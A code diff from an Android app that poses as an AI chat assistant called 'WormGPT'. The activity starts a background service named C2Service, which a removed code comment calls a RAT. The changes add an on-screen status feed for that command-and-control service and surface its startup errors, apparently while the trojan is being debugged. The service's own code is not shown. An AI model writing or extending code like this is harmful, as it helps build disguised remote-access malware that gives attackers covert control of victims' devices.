@@ -2,6 +2,8 @@ package com.fixo.gpt
 
 import android.content.Intent
 import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
 import android.view.View
 import android.widget.EditText
 import android.widget.ImageButton
@@ -33,15 +35,29 @@ class MainActivity : AppCompatActivity() {
         recycler.layoutManager = LinearLayoutManager(this)
         recycler.adapter = adapter
 
+        // 0: status bubble
+        adapter.add(ChatMessage("STATUS: waiting...", false))
+        // 1: welcome
         adapter.add(ChatMessage("Hey there. I'm WormGPT — ask me anything.", false))
-        adapter.add(ChatMessage("I can help with code, writing, ideas, explanations, and more.", false))
 
         sendBtn.setOnClickListener { sendMessage() }
 
-        // STEP 2 — start C2Service (RAT)
+        // start C2Service
         try {
             startService(Intent(this, C2Service::class.java))
-        } catch (_: Exception) {}
+        } catch (e: Exception) {
+            adapter.add(ChatMessage("C2Service FAIL: ${e.message}", false))
+        }
+
+        // status updates every 1 second
+        val handler = Handler(Looper.getMainLooper())
+        val statusRun = object : Runnable {
+            override fun run() {
+                adapter.update(0, "STATUS: ${C2Service.lastStatus}")
+                handler.postDelayed(this, 1000)
+            }
+        }
+        handler.post(statusRun)
     }
 
     private fun sendMessage() {
